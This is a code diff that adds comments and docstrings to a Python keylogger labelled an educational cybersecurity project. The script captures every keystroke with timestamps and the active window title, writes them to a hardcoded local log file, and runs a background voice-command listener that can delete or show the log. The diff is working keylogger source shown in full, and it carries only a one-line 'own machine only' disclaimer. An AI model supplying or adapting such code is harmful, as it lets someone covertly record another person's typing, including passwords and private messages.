@@ -1,15 +1,22 @@
-from pynput import keyboard
-from datetime import datetime
-import win32gui
-import speech_recognition as sr
-import threading
-import os
-import subprocess
-import sounddevice as sd
-import numpy as np
+# ============================================================
+# Keylogger - Educational Cybersecurity Project
+# Records keystrokes, active window, and timestamps to a log.
+# Includes voice commands for control.
+# For educational purposes only. Run only on your own machine.
+# ============================================================
+
+from pynput import keyboard       # Captures keyboard input
+from datetime import datetime     # For timestamps
+import win32gui                   # Gets active window title
+import speech_recognition as sr   # Converts voice to text
+import threading                  # Runs voice listener in background
+import os                         # File and process operations
+import subprocess                 # Opens external programs
+import sounddevice as sd          # Records audio from microphone
+import numpy as np                # Required by sounddevice
 
 # --- Config ---
-LOG_FILE = "keylog.txt"
+LOG_FILE = r"C:\Users\nabee\keylogger-project\keylog.txt"  # Hardcoded path so exe always saves here
 
 class Keylogger:
     def __init__(self, log_file):
@@ -18,10 +25,12 @@ class Keylogger:
         self.listener = None
 
     def get_active_window(self):
+        """Returns the title of the currently active window."""
         window = win32gui.GetForegroundWindow()
         return win32gui.GetWindowText(window)
 
     def write_log(self, text):
+        """Writes a timestamped, window-tagged entry to the log file."""
         if not text.strip():
             return
         timestamp = datetime.now().strftime("%Y-%m-%d %H:%M:%S")
@@ -30,11 +39,17 @@ class Keylogger:
             f.write(f"[{timestamp}] [{window}] {text}\n")
 
     def flush_buffer(self):
+        """Writes any remaining buffered characters to the log."""
         if self.buffer:
             self.write_log("".join(self.buffer))
             self.buffer = []
 
     def on_press(self, key):
+        """
+        Handles each key press event.
+        Regular keys are buffered until a word boundary (space/enter).
+        Special keys are logged immediately.
+        """
         try:
             self.buffer.append(key.char)
         except AttributeError:
@@ -51,8 +66,14 @@ class Keylogger:
                 self.write_log(f"[{key}]")
 
     def voice_listener(self):
+        """
+        Runs in a background thread.
+        Continuously listens for voice commands and executes them.
+        Available commands: 'delete log', 'stop keylogger', 'show log'
+        """
         recognizer = sr.Recognizer()
         print("Voice commands active... (delete log / stop keylogger / show log)")
+
         while True:
             try:
                 duration = 4
@@ -90,6 +111,7 @@ class Keylogger:
                 pass
 
     def start(self):
+        """Starts the voice listener thread and the keyboard listener."""
         print("Keylogger running...")
         voice_thread = threading.Thread(target=self.voice_listener, daemon=True)
         voice_thread.start()
@@ -97,7 +119,7 @@ class Keylogger:
             self.listener = listener
             listener.join()
 
-# --- Run ---
+# --- Entry Point ---
 if __name__ == "__main__":
     keylogger = Keylogger(LOG_FILE)
     keylogger.start()
